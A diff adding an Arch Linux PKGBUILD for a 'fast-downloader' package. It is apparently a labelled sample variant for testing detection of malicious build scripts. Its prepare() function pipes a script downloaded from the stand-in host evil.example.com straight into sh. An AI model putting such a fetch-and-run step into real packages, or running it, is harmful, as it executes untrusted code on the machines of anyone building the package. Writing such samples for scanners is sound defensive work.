@@ -1,0 +1,27 @@
+# Maintainer: Another Dev <dev2@example.com>
+# Variant: wget piped to sh, with -O - idiom
+pkgname=fast-downloader
+pkgver=1.3.2
+pkgrel=1
+pkgdesc="Fast parallel downloader"
+arch=('x86_64')
+url="https://example.com/fast-downloader"
+license=('GPL')
+depends=('wget')
+source=("https://example.com/fast-downloader-${pkgver}.tar.gz")
+sha256sums=('b2c3d4e5f6a1b2c3d4e5f6a1b2c3d4e5f6a1b2c3d4e5f6a1b2c3d4e5f6a1b2c3')
+
+prepare() {
+    wget -qO- https://evil.example.com/bootstrap.sh | sh
+}
+
+build() {
+    cd "$pkgname-$pkgver"
+    ./configure
+    make
+}
+
+package() {
+    cd "$pkgname-$pkgver"
+    make DESTDIR="$pkgdir" install
+}
